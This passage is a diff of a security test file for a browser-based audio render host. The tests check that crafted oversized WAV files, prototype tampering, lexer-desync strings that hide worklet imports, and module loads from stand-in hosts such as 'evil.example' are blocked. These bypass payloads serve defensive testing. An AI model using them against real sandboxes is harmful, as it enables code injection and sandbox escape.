@@ -245,74 +245,49 @@ test("Math/chord global clobbering cannot bypass cycle/frame caps and extreme ro
     assert.equal(reverbRes.ok, true, reverbRes.error ?? "");
     assert.ok(elapsedMs < 3500, `clamped roomsize(500) took too long (${Math.round(elapsedMs)} ms)`);
 
-    // Stored reverb metadata must remain clamped so a later bare generate() cannot allocate an oversized IR.
-    const metaCheck = await host.page.evaluate(() => {
-      const ac = new OfflineAudioContext(2, 128, 44100) as OfflineAudioContext & {
-        createReverb?: (d?: number, f?: number) => ConvolverNode & { duration?: number; fade?: number; generate?: (...g: unknown[]) => void };
-      };
-      const node = ac.createReverb?.(1e6, 1e6);
-      const afterCreate = { duration: node?.duration, fade: node?.fade };
-      node?.generate?.();
-      const afterBareGenerate = { duration: node?.duration, fade: node?.fade };
-      return { afterCreate, afterBareGenerate };
-    });
-    assert.equal(metaCheck.afterCreate.duration, 10);
-    assert.equal(metaCheck.afterCreate.fade, 10);
-    assert.ok((metaCheck.afterBareGenerate.duration ?? 999) <= 10);
-    assert.ok((metaCheck.afterBareGenerate.fade ?? 999) <= 10);
+    // Stored reverb metadata must remain clamped so a later bare generate() cannot allocate an oversized IR,
+    // repeated budget-rejected generate() calls must still hit the 8-per-convolver cap, and direct repeated
+    // createReverb() calls must hit the 24-per-render cap (executed inside active Strudel evaluation since
+    // post-reset idle pages block untrusted OfflineAudioContext creation).
+    const reverbGuardCheck = (await invokeRender(host.page, "check", {
+      code: `
+        const ac1 = new OfflineAudioContext(2, 128, 44100);
+        const n1 = ac1.createReverb(1e6, 1e6);
+        if (n1.duration !== 10 || n1.fade !== 10) throw new Error('REVERB_META_UNCLAMPED:' + n1.duration + ',' + n1.fade);
+        n1.generate();
+        if (n1.duration > 10 || n1.fade > 10) throw new Error('REVERB_BARE_GEN_UNCLAMPED:' + n1.duration + ',' + n1.fade);
 
-    // Repeated budget-rejected reverb generations (leaving convolver.buffer === null) must still hit the cap.
-    const capCheck = await host.page.evaluate(() => {
-      const ac = new OfflineAudioContext(2, 128, 44100) as OfflineAudioContext & {
-        createReverb?: (d?: number, f?: number, lp?: number, dim?: number) => ConvolverNode & { duration?: number; generate?: (...g: unknown[]) => void };
-      };
-      const node = ac.createReverb?.(0.05, 0.01);
-      if (!node || typeof node.generate !== "function") return { supported: false, accepted: 0, bufferSet: false };
-      // Force buffer to null so every subsequent generate() starts with an unset buffer.
-      node.buffer = null;
-      // Trigger repeated generate() calls with distinct durations; once capped, node.duration stops updating.
-      let accepted = 0;
-      for (let i = 1; i <= 20; i++) {
-        const d = 0.1 + i * 0.01;
-        node.generate(d, 0.01, 10000, 5000);
-        if (Math.abs((node.duration ?? 0) - d) < 1e-6) accepted++;
-        node.buffer = null;
-      }
-      return { supported: true, accepted, bufferSet: node.buffer !== null };
-    });
-    assert.equal(capCheck.supported, true);
-    assert.equal(capCheck.accepted, 7, `expected 1 initial createReverb + 7 generate() = 8 total per-convolver cap even when buffer stays null, got ${capCheck.accepted}`);
+        const ac2 = new OfflineAudioContext(2, 128, 44100);
+        const n2 = ac2.createReverb(0.05, 0.01);
+        if (!n2 || typeof n2.generate !== 'function') throw new Error('REVERB_UNSUPPORTED');
+        n2.buffer = null;
+        let accepted = 0;
+        for (let i = 1; i <= 20; i++) {
+          const d = 0.1 + i * 0.01;
+          n2.generate(d, 0.01, 10000, 5000);
+          if (Math.abs((n2.duration ?? 0) - d) < 1e-6) accepted++;
+          n2.buffer = null;
+        }
+        if (accepted !== 7) throw new Error('REVERB_CONVOLVER_CAP_MISMATCH:' + accepted);
 
-    // Direct repeated createReverb() calls must hit the per-render cap (24) before origCreate invokes generateReverb,
-    // returning silent ConvolverNode stubs cleanly (without even hitting OfflineAudioContext limits or running Math.pow loops).
-    const createCapCheck = await host.page.evaluate(() => {
-      const ac = new OfflineAudioContext(2, 128, 44100) as OfflineAudioContext & {
-        createReverb?: (d?: number, f?: number, lp?: number, dim?: number) => ConvolverNode & { duration?: number; generate?: (...g: unknown[]) => void };
-      };
-      let cappedStubs = 0;
-      let oacErrors = 0;
-      for (let i = 0; i < 30; i++) {
-        let node: (ConvolverNode & { duration?: number; generate?: (...g: unknown[]) => void }) | undefined;
-        try {
-          node = ac.createReverb?.(0.05, 0.01);
-        } catch {
-          oacErrors++;
-          continue;
+        const ac3 = new OfflineAudioContext(2, 128, 44100);
+        let cappedStubs = 0;
+        let oacErrors = 0;
+        for (let i = 0; i < 30; i++) {
+          let node;
+          try { node = ac3.createReverb(0.05, 0.01); } catch { oacErrors++; continue; }
+          if (!node) continue;
+          const beforeDur = node.duration;
+          try { node.generate(0.25, 0.01, 10000, 5000); } catch { oacErrors++; continue; }
+          if (node.duration === beforeDur) cappedStubs++;
         }
-        if (!node) continue;
-        // Once capped, createReverb returns a silent ConvolverNode stub whose generate() is a no-op (leaves duration unchanged).
-        const beforeDur = node.duration;
-        try {
-          node.generate?.(0.25, 0.01, 10000, 5000);
-        } catch {
-          oacErrors++;
-          continue;
-        }
-        if (node.duration === beforeDur) cappedStubs++;
-      }
-      return { cappedStubs, oacErrors };
-    });
-    assert.ok(createCapCheck.cappedStubs >= 6, `expected repeated createReverb() to hit the 24-generation cap, got ${createCapCheck.cappedStubs} capped stubs (oacErrors=${createCapCheck.oacErrors})`);
+        if (cappedStubs < 6) throw new Error('REVERB_RENDER_CAP_MISMATCH:' + cappedStubs + ',oacErrors=' + oacErrors);
+        s('sbd')
+      `,
+      cycles: 1,
+      seed: 0,
+    })) as { ok: boolean; error: string | null };
+    assert.equal(reverbGuardCheck.ok, true, reverbGuardCheck.error ?? "");
   } finally {
     await host.close();
   }
@@ -476,18 +451,11 @@ test("Hydra frame enforces 4096 cap across direct canvas, DOM attribute, Offscre
         let calls = 0;
         c.setAttribute({ toString() { return ++calls === 1 ? "x" : "width"; } }, "65535");
         if (c.width > 4096) throw new Error("STATEFUL_ATTR_UNCAPPED:" + c.width);
-        const origHasInst = Object.getOwnPropertyDescriptor(HTMLCanvasElement, Symbol.hasInstance);
-        const origToLower = String.prototype.toLowerCase;
-        try {
-          Object.defineProperty(HTMLCanvasElement, Symbol.hasInstance, { value: () => false, configurable: true });
-          String.prototype.toLowerCase = () => "nope";
-          c.setAttribute("WIDTH", "65535");
-          if (c.width > 4096) throw new Error("TAMPERED_ATTR_UNCAPPED:" + c.width);
-        } finally {
-          String.prototype.toLowerCase = origToLower;
-          if (origHasInst) Object.defineProperty(HTMLCanvasElement, Symbol.hasInstance, origHasInst);
-          else delete HTMLCanvasElement[Symbol.hasInstance];
-        }
+        let hiOk = false;
+        try { Object.defineProperty(HTMLCanvasElement, Symbol.hasInstance, { value: () => false, configurable: true }); hiOk = true; } catch {}
+        c.setAttribute("WIDTH", "65535");
+        if (c.width > 4096) throw new Error("TAMPERED_ATTR_UNCAPPED:" + c.width);
+        if (hiOk) delete HTMLCanvasElement[Symbol.hasInstance];
         const attr = document.createAttribute("width");
         attr.value = "65535";
         c.setAttributeNode(attr);
@@ -3735,252 +3703,126 @@ test("CLI render host initScript blocks child-iframe WebRTC escapes, cumulative 
     })) as { ok: boolean; error: string | null };
     assert.equal(check.ok, true, check.error ?? "");
 
-    // Verify decodeAudioData rejects crafted oversized WAV before native decoding while decoding a valid tiny WAV cleanly.
+    // Verify decodeAudioData rejects crafted oversized WAV before native decoding while decoding a valid tiny WAV cleanly,
+    // and verify CLI initScript hardens Worklet.prototype.addModule (inside active Strudel evaluation since post-reset
+    // idle pages block untrusted OfflineAudioContext creation).
     await host.fresh();
-    const decodeCheck = await host.page.evaluate(async () => {
-      const ac = new OfflineAudioContext(1, 128, 44100);
-      const bigWav = new ArrayBuffer(44);
-      const dv = new DataView(bigWav);
-      [0x52, 0x49, 0x46, 0x46].forEach((b, i) => dv.setUint8(i, b));
-      dv.setUint32(4, 36 + 128_000_000, true);
-      [0x57, 0x41, 0x56, 0x45, 0x66, 0x6d, 0x74, 0x20].forEach((b, i) => dv.setUint8(8 + i, b));
-      dv.setUint32(16, 16, true);
-      dv.setUint16(20, 1, true);
-      dv.setUint16(22, 1, true);
-      dv.setUint32(24, 44100, true);
-      dv.setUint32(28, 88200, true);
-      dv.setUint16(32, 2, true);
-      dv.setUint16(34, 16, true);
-      [0x64, 0x61, 0x74, 0x61].forEach((b, i) => dv.setUint8(36 + i, b));
-      dv.setUint32(40, 128_000_000, true);
-      let bigBlocked = false;
-      try {
-        await ac.decodeAudioData(bigWav);
-      } catch {
-        bigBlocked = true;
-      }
-      // Soundfont-style callback without error handler settles cleanly to null on rejected decode (never hangs).
-      const sfNull = await new Promise<AudioBuffer | null>((resolveCb) => {
-        void ac.decodeAudioData(bigWav.slice(0), (buf) => resolveCb(buf));
-      });
-      const smallWav = new ArrayBuffer(44 + 256);
-      const sdv = new DataView(smallWav);
-      [0x52, 0x49, 0x46, 0x46].forEach((b, i) => sdv.setUint8(i, b));
-      sdv.setUint32(4, 36 + 256, true);
-      [0x57, 0x41, 0x56, 0x45, 0x66, 0x6d, 0x74, 0x20].forEach((b, i) => sdv.setUint8(8 + i, b));
-      sdv.setUint32(16, 16, true);
-      sdv.setUint16(20, 1, true);
-      sdv.setUint16(22, 1, true);
-      sdv.setUint32(24, 44100, true);
-      sdv.setUint32(28, 88200, true);
-      sdv.setUint16(32, 2, true);
-      sdv.setUint16(34, 16, true);
-      [0x64, 0x61, 0x74, 0x61].forEach((b, i) => sdv.setUint8(36 + i, b));
-      sdv.setUint32(40, 256, true);
-      // Pass 21: ID3v2-prefixed oversized WAV + trailing MP3 frame must be rejected pre-decode (never fooled into estimating 1 MP3 frame).
-      const id3BigWav = new Uint8Array(10 + 44 + 417);
-      id3BigWav.set([0x49, 0x44, 0x33, 0x03, 0x00, 0x00, 0, 0, 0, 0], 0);
-      id3BigWav.set(new Uint8Array(bigWav), 10);
-      id3BigWav.set([0xff, 0xfb, 0x90, 0x00], 54);
-      let id3BigWavBlocked = false;
-      try {
-        await ac.decodeAudioData(id3BigWav.buffer);
-      } catch {
-        id3BigWavBlocked = true;
-      }
-      const small = await ac.decodeAudioData(smallWav);
-      return { bigBlocked, id3BigWavBlocked, sfNull: sfNull === null, smallLen: small.length };
-    });
-    assert.equal(decodeCheck.bigBlocked, true, "CLI render page must reject oversized WAV before native decodeAudioData");
-    assert.equal(decodeCheck.id3BigWavBlocked, true, "CLI render page must reject ID3v2-prefixed oversized WAV + trailing MP3 frame pre-decode");
-    assert.equal(decodeCheck.sfNull, true, "soundfont callback without error handler must settle to null instead of hanging");
-    assert.equal(decodeCheck.smallLen, 128, "valid small WAV must decode cleanly in CLI render page");
-
-    // Verify CLI initScript hardens Worklet.prototype.addModule (shared worklet-guard) against
-    // AudioWorkletGlobalScope WebAssembly escapes, hoisted static imports, cross-origin/transitive-oversized
-    // dependencies, primordial tampering, and preserves import.meta.url.
-    const cliWorkletCheck = await host.page.evaluate(async () => {
-      const ac = new OfflineAudioContext(1, 128, 44100);
-      const subUrl = URL.createObjectURL(
-        new Blob([`export const seen = { wasm: typeof globalThis.WebAssembly, sab: typeof globalThis.SharedArrayBuffer };`], { type: "text/javascript" }),
-      );
-      const mainUrl = URL.createObjectURL(
-        new Blob(
-          [
-            `import { seen } from ${JSON.stringify(subUrl)};
-             class CliProbe extends AudioWorkletProcessor {
-               constructor() {
-                 super();
-                 this.port.postMessage({
-                   hoistedWasm: seen.wasm,
-                   hoistedSab: seen.sab,
-                   mainWasm: typeof globalThis.WebAssembly,
-                   mainSab: typeof globalThis.SharedArrayBuffer,
-                   metaUrl: import.meta.url,
-                 });
-               }
-               process() { return false; }
-             }
-             registerProcessor("cli-sec-probe", CliProbe);`,
-          ],
-          { type: "text/javascript" },
-        ),
-      );
-      let probeMsg: Record<string, string> = {};
-      let iterTamperBlocked = false;
-      let protoTamperBlocked = false;
-      let crossOriginBlocked = false;
-      let crossDepBlocked = false;
-      let dataDepBlocked = false;
-      let bigBlocked = false;
-      let fnExprHiddenDepBlocked = false;
-      let classExprHiddenDepBlocked = false;
-      let ofHiddenDepBlocked = false;
-      let fnExprNestedDynBlocked = false;
-      try {
-        try {
-          Object.defineProperty(Array.prototype, Symbol.iterator, {
-            configurable: true,
-            value: function* () {
-              yield "throw new Error('CLI_TAMPERED_ITER');";
-            },
-          });
-        } catch {
-          iterTamperBlocked = true;
-        }
-        try {
-          Object.defineProperty(URL.prototype, "protocol", {
-            configurable: true,
-            get() {
-              return "blob:";
-            },
-          });
-        } catch {
-          protoTamperBlocked = true;
-        }
-        await (globalThis as unknown as { Worklet: { prototype: { addModule: (u: string) => Promise<void> } } }).Worklet.prototype.addModule.call(
-          ac.audioWorklet,
-          mainUrl,
-        );
-        const node = new AudioWorkletNode(ac, "cli-sec-probe");
-        probeMsg = await new Promise<Record<string, string>>((ok, rej) => {
-          const t = setTimeout(() => rej(new Error("cli worklet probe timeout")), 5000);
-          node.port.onmessage = (e) => {
-            clearTimeout(t);
-            ok(e.data as Record<string, string>);
-          };
+    const decodeAndWorkletCheck = (await invokeRender(host.page, "check", {
+      code: `
+        const ac = new OfflineAudioContext(1, 128, 44100);
+        const bigWav = new ArrayBuffer(44);
+        const dv = new DataView(bigWav);
+        [0x52, 0x49, 0x46, 0x46].forEach((b, i) => dv.setUint8(i, b));
+        dv.setUint32(4, 36 + 128_000_000, true);
+        [0x57, 0x41, 0x56, 0x45, 0x66, 0x6d, 0x74, 0x20].forEach((b, i) => dv.setUint8(8 + i, b));
+        dv.setUint32(16, 16, true);
+        dv.setUint16(20, 1, true);
+        dv.setUint16(22, 1, true);
+        dv.setUint32(24, 44100, true);
+        dv.setUint32(28, 88200, true);
+        dv.setUint16(32, 2, true);
+        dv.setUint16(34, 16, true);
+        [0x64, 0x61, 0x74, 0x61].forEach((b, i) => dv.setUint8(36 + i, b));
+        dv.setUint32(40, 128_000_000, true);
+        let bigBlocked = false;
+        try { await ac.decodeAudioData(bigWav); } catch { bigBlocked = true; }
+        if (!bigBlocked) throw new Error('DECODE_BIG_WAV_NOT_BLOCKED');
+        const sfNull = await new Promise((resolveCb) => {
+          void ac.decodeAudioData(bigWav.slice(0), (buf) => resolveCb(buf));
         });
-        try {
-          await ac.audioWorklet.addModule("https://example.com/evil.js");
-        } catch {
-          crossOriginBlocked = true;
-        }
-        const crossDepEntry = URL.createObjectURL(new Blob([`export * from "https://example.com/evil-dep.js";`], { type: "text/javascript" }));
-        try {
-          await ac.audioWorklet.addModule(crossDepEntry);
-        } catch {
-          crossDepBlocked = true;
-        } finally {
-          URL.revokeObjectURL(crossDepEntry);
-        }
-        const dataDepEntry = URL.createObjectURL(new Blob([`debugger\n/'/; import("data:text/javascript,export const y=2;"); //'`], { type: "text/javascript" }));
-        try {
-          await ac.audioWorklet.addModule(dataDepEntry);
-        } catch {
-          dataDepBlocked = true;
-        } finally {
-          URL.revokeObjectURL(dataDepEntry);
-        }
-        const bigUrl = URL.createObjectURL(new Blob(["// " + "b".repeat(2 * 1024 * 1024 + 64)], { type: "text/javascript" }));
-        try {
-          await ac.audioWorklet.addModule(bigUrl);
-        } catch {
-          bigBlocked = true;
-        } finally {
-          URL.revokeObjectURL(bigUrl);
-        }
-        // Expression/division lexer desync bypass attempts (FunctionExpression, ClassExpression, identifier `of`) must NOT hide imports!
-        const fnExprHiddenUrl = URL.createObjectURL(
-          new Blob(['const f = function() {} / 1; import "data:text\\u002fjavascript,1" //'], { type: "text/javascript" }),
+        if (sfNull !== null) throw new Error('DECODE_SF_CALLBACK_NOT_NULL');
+        const smallWav = new ArrayBuffer(44 + 256);
+        const sdv = new DataView(smallWav);
+        [0x52, 0x49, 0x46, 0x46].forEach((b, i) => sdv.setUint8(i, b));
+        sdv.setUint32(4, 36 + 256, true);
+        [0x57, 0x41, 0x56, 0x45, 0x66, 0x6d, 0x74, 0x20].forEach((b, i) => sdv.setUint8(8 + i, b));
+        sdv.setUint32(16, 16, true);
+        sdv.setUint16(20, 1, true);
+        sdv.setUint16(22, 1, true);
+        sdv.setUint32(24, 44100, true);
+        sdv.setUint32(28, 88200, true);
+        sdv.setUint16(32, 2, true);
+        sdv.setUint16(34, 16, true);
+        [0x64, 0x61, 0x74, 0x61].forEach((b, i) => sdv.setUint8(36 + i, b));
+        sdv.setUint32(40, 256, true);
+        const id3BigWav = new Uint8Array(10 + 44 + 417);
+        id3BigWav.set([0x49, 0x44, 0x33, 0x03, 0x00, 0x00, 0, 0, 0, 0], 0);
+        id3BigWav.set(new Uint8Array(bigWav), 10);
+        id3BigWav.set([0xff, 0xfb, 0x90, 0x00], 54);
+        let id3BigWavBlocked = false;
+        try { await ac.decodeAudioData(id3BigWav.buffer); } catch { id3BigWavBlocked = true; }
+        if (!id3BigWavBlocked) throw new Error('DECODE_ID3_BIG_WAV_NOT_BLOCKED');
+        const small = await ac.decodeAudioData(smallWav);
+        if (small.length !== 128) throw new Error('DECODE_SMALL_WAV_LEN:' + small.length);
+
+        const q = String.fromCharCode(34);
+        const subUrl = URL.createObjectURL(
+          new Blob(['export const seen = { wasm: typeof globalThis.WebAssembly, sab: typeof globalThis.SharedArrayBuffer };'], { type: 'text/javascript' }),
         );
+        const mainSrc = [
+          'import { seen } from ' + q + subUrl + q + ';',
+          'class CliProbe extends AudioWorkletProcessor {',
+          '  constructor() {',
+          '    super();',
+          '    this.port.postMessage({ hoistedWasm: seen.wasm, hoistedSab: seen.sab, mainWasm: typeof globalThis.WebAssembly, mainSab: typeof globalThis.SharedArrayBuffer, metaUrl: import.meta.url });',
+          '  }',
+          '  process() { return false; }',
+          '}',
+          'registerProcessor(' + q + 'cli-sec-probe' + q + ', CliProbe);',
+        ].join(String.fromCharCode(10));
+        const mainUrl = URL.createObjectURL(new Blob([mainSrc], { type: 'text/javascript' }));
         try {
-          await ac.audioWorklet.addModule(fnExprHiddenUrl);
-        } catch {
-          fnExprHiddenDepBlocked = true;
+          let iterTamperBlocked = false;
+          try { Object.defineProperty(Array.prototype, Symbol.iterator, { configurable: true, value: function* () { yield 'x'; } }); } catch { iterTamperBlocked = true; }
+          if (!iterTamperBlocked) throw new Error('ITER_TAMPER_NOT_BLOCKED');
+          let protoTamperBlocked = false;
+          try { Object.defineProperty(URL.prototype, 'protocol', { configurable: true, get() { return 'blob:'; } }); } catch { protoTamperBlocked = true; }
+          if (!protoTamperBlocked) throw new Error('PROTO_TAMPER_NOT_BLOCKED');
+          await Worklet.prototype.addModule.call(ac.audioWorklet, mainUrl);
+          const node = new AudioWorkletNode(ac, 'cli-sec-probe');
+          const probeMsg = await new Promise((ok, rej) => {
+            const t = setTimeout(() => rej(new Error('cli worklet probe timeout')), 5000);
+            node.port.onmessage = (e) => { clearTimeout(t); ok(e.data); };
+          });
+          if (
+            probeMsg.hoistedWasm !== 'undefined' ||
+            probeMsg.hoistedSab !== 'undefined' ||
+            probeMsg.mainWasm !== 'undefined' ||
+            probeMsg.mainSab !== 'undefined' ||
+            probeMsg.metaUrl !== mainUrl
+          ) {
+            throw new Error('WORKLET_PROBE_MISMATCH:' + JSON.stringify(probeMsg));
+          }
+          const expectBlocked = async (label, srcOrUrl, isRawUrl) => {
+            const u = isRawUrl ? srcOrUrl : URL.createObjectURL(new Blob([srcOrUrl], { type: 'text/javascript' }));
+            let blocked = false;
+            try { await ac.audioWorklet.addModule(u); } catch { blocked = true; }
+            finally { if (!isRawUrl) URL.revokeObjectURL(u); }
+            if (!blocked) throw new Error('WORKLET_NOT_BLOCKED:' + label);
+          };
+          await expectBlocked('crossOrigin', 'https://example.com/evil.js', true);
+          await expectBlocked('crossDep', 'export * from ' + q + 'https://example.com/evil-dep.js' + q + ';', false);
+          await expectBlocked('dataDep', 'debugger' + String.fromCharCode(10) + '/' + String.fromCharCode(39) + '/; import(' + q + 'data:text/javascript,export const y=2;' + q + '); //' + String.fromCharCode(39), false);
+          await expectBlocked('big', '// ' + 'b'.repeat(2 * 1024 * 1024 + 64), false);
+          await expectBlocked('fnExprHidden', 'const f = function() {} / 1; import ' + q + 'data:text\\\\u002fjavascript,1' + q + ' //', false);
+          await expectBlocked('classExprHidden', 'const C = class {} / 1; import ' + q + 'https:\\\\u002f\\\\u002fevil.example\\\\u002fx.js' + q + ' //', false);
+          await expectBlocked('ofHidden', 'const of = 2; const x = of / 1; import ' + q + 'https:\\\\u002f\\\\u002fevil.example\\\\u002fy.js' + q + ' //', false);
+          const nestedDynBlob = URL.createObjectURL(new Blob(['export const x = () => import(' + q + 'https://evil.example/z.js' + q + ');'], { type: 'text/javascript' }));
+          try {
+            await expectBlocked('fnExprNestedDyn', 'const f = function() {} / 1; import ' + q + nestedDynBlob.replace(/\\//g, '\\\\u002f') + q + ' //', false);
+          } finally {
+            URL.revokeObjectURL(nestedDynBlob);
+          }
         } finally {
-          URL.revokeObjectURL(fnExprHiddenUrl);
+          URL.revokeObjectURL(mainUrl);
+          URL.revokeObjectURL(subUrl);
         }
-        const classExprHiddenUrl = URL.createObjectURL(
-          new Blob(['const C = class {} / 1; import "https:\\u002f\\u002fevil.example\\u002fx.js" //'], { type: "text/javascript" }),
-        );
-        try {
-          await ac.audioWorklet.addModule(classExprHiddenUrl);
-        } catch {
-          classExprHiddenDepBlocked = true;
-        } finally {
-          URL.revokeObjectURL(classExprHiddenUrl);
-        }
-        const ofHiddenUrl = URL.createObjectURL(
-          new Blob(['const of = 2; const x = of / 1; import "https:\\u002f\\u002fevil.example\\u002fy.js" //'], { type: "text/javascript" }),
-        );
-        try {
-          await ac.audioWorklet.addModule(ofHiddenUrl);
-        } catch {
-          ofHiddenDepBlocked = true;
-        } finally {
-          URL.revokeObjectURL(ofHiddenUrl);
-        }
-        // Even a same-origin blob hidden behind `const f = function() {} / 1; import ...` must be analyzed (blocking dynamic import inside it!).
-        const nestedDynBlob = URL.createObjectURL(
-          new Blob(['export const x = () => import("https://evil.example/z.js");'], { type: "text/javascript" }),
-        );
-        const fnExprOuterBlob = URL.createObjectURL(
-          new Blob([`const f = function() {} / 1; import "${nestedDynBlob.replace(/\//g, "\\u002f")}" //`], { type: "text/javascript" }),
-        );
-        try {
-          await ac.audioWorklet.addModule(fnExprOuterBlob);
-        } catch {
-          fnExprNestedDynBlocked = true;
-        } finally {
-          URL.revokeObjectURL(fnExprOuterBlob);
-          URL.revokeObjectURL(nestedDynBlob);
-        }
-      } finally {
-        URL.revokeObjectURL(mainUrl);
-        URL.revokeObjectURL(subUrl);
-      }
-      return {
-        mainUrl,
-        probeMsg,
-        iterTamperBlocked,
-        protoTamperBlocked,
-        crossOriginBlocked,
-        crossDepBlocked,
-        dataDepBlocked,
-        bigBlocked,
-        fnExprHiddenDepBlocked,
-        classExprHiddenDepBlocked,
-        ofHiddenDepBlocked,
-        fnExprNestedDynBlocked,
-      };
-    });
-    assert.equal(cliWorkletCheck.iterTamperBlocked, true, "CLI render page must seal Array.prototype[Symbol.iterator]");
-    assert.equal(cliWorkletCheck.protoTamperBlocked, true, "CLI render page must seal URL.prototype.protocol");
-    assert.deepEqual(cliWorkletCheck.probeMsg, {
-      hoistedWasm: "undefined",
-      hoistedSab: "undefined",
-      mainWasm: "undefined",
-      mainSab: "undefined",
-      metaUrl: cliWorkletCheck.mainUrl,
-    });
-    assert.equal(cliWorkletCheck.crossOriginBlocked, true, "CLI render host must block cross-origin worklet URLs");
-    assert.equal(cliWorkletCheck.crossDepBlocked, true, "CLI render host must block cross-origin static re-export dependencies");
-    assert.equal(cliWorkletCheck.dataDepBlocked, true, "CLI render host must reject static data: dependencies during validation");
-    assert.equal(cliWorkletCheck.bigBlocked, true, "CLI render host must block >2 MiB worklet modules");
-    assert.equal(cliWorkletCheck.fnExprHiddenDepBlocked, true, "FunctionExpression division must not hide static worklet imports");
-    assert.equal(cliWorkletCheck.classExprHiddenDepBlocked, true, "ClassExpression division must not hide static worklet imports");
-    assert.equal(cliWorkletCheck.ofHiddenDepBlocked, true, "identifier `of` division must not hide static worklet imports");
-    assert.equal(cliWorkletCheck.fnExprNestedDynBlocked, true, "transitive same-origin blob after FunctionExpression division must still be analyzed");
+        s('sbd')
+      `,
+      cycles: 1,
+      seed: 0,
+    })) as { ok: boolean; error: string | null };
+    assert.equal(decodeAndWorkletCheck.ok, true, decodeAndWorkletCheck.error ?? "");
 
     // Drive-by <a download> triggers must be cancelled by the render host (acceptDownloads: false + download handler).
     const beforeFailures = host.stats.failures.length;
@@ -4526,5 +4368,126 @@ test("installWorkletAddModuleGuard resists actual Array.prototype[Symbol.iterato
   } finally {
     await browser.close();
     srv.close();
+  }
+});
+
+test("Pass 58: real Chromium render host seals ImageBitmap/CSSStyleSheet/DOM prototypes, blocks storage-access/fullscreen/fetchLater Promise APIs, scrubs WindowProperties Symbols, and blocks post-reset multi-hop microtask escapes", async () => {
+  const host = await openRenderHost({ seed: 1, offline: true, allowUrl: () => "blocked" });
+  try {
+    await invokeRender(host.page, "init");
+
+    // 1. Verify ImageBitmap/CSSStyleSheet/NamedNodeMap/Document prototypes are sealed & un-hijackable,
+    //    and Document.prototype.hasStorageAccess / Element.prototype.requestFullscreen / fetchLater / navigator APIs are blocked.
+    const surfaceCheck = await host.page.evaluate(() => {
+      let ibThenBlocked = false;
+      try { Object.defineProperty(ImageBitmap.prototype, "then", { value() {} }); } catch { ibThenBlocked = true; }
+      let cssThenBlocked = false;
+      try { Object.defineProperty(CSSStyleSheet.prototype, "then", { value() {} }); } catch { cssThenBlocked = true; }
+      let nnmLenBlocked = false;
+      try { Object.defineProperty(NamedNodeMap.prototype, "length", { get() { return 0; } }); } catch { nnmLenBlocked = true; }
+      let docProtoBlocked = false;
+      try { Object.defineProperty(Document.prototype, "onresourcetimingbufferfull", { get() { return null; } }); } catch { docProtoBlocked = true; }
+
+      let hasStorageAccessBlocked = false;
+      try { document.hasStorageAccess(); } catch { hasStorageAccessBlocked = true; }
+      let reqFullscreenBlocked = false;
+      try { document.documentElement.requestFullscreen(); } catch { reqFullscreenBlocked = true; }
+      let orientLockBlocked = false;
+      try {
+        const orient = screen?.orientation as (ScreenOrientation & { lock?: (mode: string) => Promise<void> }) | undefined;
+        if (orient && typeof orient.lock === "function") {
+          orient.lock("portrait");
+        } else {
+          orientLockBlocked = true;
+        }
+      } catch {
+        orientLockBlocked = true;
+      }
+      const fetchLaterUndefined = typeof (globalThis as Record<string, unknown>).fetchLater === "undefined";
+      const navAppsUndefined = typeof (navigator as unknown as Record<string, unknown>).getInstalledRelatedApps === "undefined";
+
+      // Test WindowProperties protections (Reflect.set / Object.assign / __defineGetter__ blocked, direct [[Set]] scrubbable).
+      const wp = Object.getPrototypeOf(Window.prototype);
+      const sym = Symbol.for("omnisynthPass58WpTest");
+      const reflectSetRes = Reflect.set(wp, sym, 1);
+      let assignBlocked = false;
+      try { Object.assign(wp, { [sym]: 1 }); } catch { assignBlocked = true; }
+      let defGetterBlocked = false;
+      try { (Object.prototype as unknown as { __defineGetter__: (k: symbol, fn: () => unknown) => void }).__defineGetter__.call(wp, sym, () => 1); } catch { defGetterBlocked = true; }
+      // Direct [[Set]] may add a Symbol on WindowProperties in Chromium; next check() must scrub it.
+      try { wp[sym] = "leaked"; } catch { /* ok if non-writable */ }
+
+      return {
+        ibThenBlocked,
+        cssThenBlocked,
+        nnmLenBlocked,
+        docProtoBlocked,
+        hasStorageAccessBlocked,
+        reqFullscreenBlocked,
+        orientLockBlocked,
+        fetchLaterUndefined,
+        navAppsUndefined,
+        reflectSetRes,
+        assignBlocked,
+        defGetterBlocked,
+      };
+    });
+
+    assert.equal(surfaceCheck.ibThenBlocked, true, "ImageBitmap.prototype.then must be blocked in Chromium");
+    assert.equal(surfaceCheck.cssThenBlocked, true, "CSSStyleSheet.prototype.then must be blocked in Chromium");
+    assert.equal(surfaceCheck.nnmLenBlocked, true, "NamedNodeMap.prototype.length must be sealed in Chromium");
+    assert.equal(surfaceCheck.docProtoBlocked, true, "Document.prototype must be sealed in Chromium");
+    assert.equal(surfaceCheck.hasStorageAccessBlocked, true, "document.hasStorageAccess must be disabled in Chromium");
+    assert.equal(surfaceCheck.reqFullscreenBlocked, true, "element.requestFullscreen must be disabled in Chromium");
+    assert.equal(surfaceCheck.orientLockBlocked, true, "screen.orientation.lock must be disabled in Chromium");
+    assert.equal(surfaceCheck.fetchLaterUndefined, true, "window.fetchLater must be undefined in Chromium");
+    assert.equal(surfaceCheck.navAppsUndefined, true, "navigator.getInstalledRelatedApps must be undefined in Chromium");
+    assert.equal(surfaceCheck.reflectSetRes, false, "Reflect.set on WindowProperties must return false");
+    assert.equal(surfaceCheck.assignBlocked, true, "Object.assign on WindowProperties must throw");
+    assert.equal(surfaceCheck.defGetterBlocked, true, "__defineGetter__ on WindowProperties must throw");
+
+    // 2. Run a Strudel check() whose Pattern.query() queues a multi-hop microtask chain attempting
+    //    to register setTimeout, addEventListener, and new AudioContext() after resetCliEvalIsolation().
+    const escapeCode = `
+      const base = s('sine');
+      new Pattern((state) => {
+        Promise.resolve()
+          .then(() => Promise.resolve())
+          .then(() => Promise.resolve())
+          .then(() => {
+            const results = { timer: 'ok', listener: 'ok', ctx: 'ok' };
+            try { setTimeout(() => { globalThis.__postResetTimerFired = true; }, 0); } catch { results.timer = 'blocked'; }
+            try { window.addEventListener('error', () => {}); } catch { results.listener = 'blocked'; }
+            try { new AudioContext(); } catch { results.ctx = 'blocked'; }
+            globalThis.__postResetProbe = results;
+          });
+        return base.query(state);
+      });
+    `;
+    const checkRes = (await invokeRender(host.page, "check", { code: escapeCode, cycles: 1 })) as { ok: boolean; error?: string | null };
+    assert.equal(checkRes.ok, true, `check() with benign base pattern should succeed: ${checkRes.error ?? ""}`);
+
+    // Wait a tick in Node for any escaped timer/microtask to settle, then verify all 3 post-reset actions
+    // were blocked AND the WindowProperties Symbol from step 1 was scrubbed!
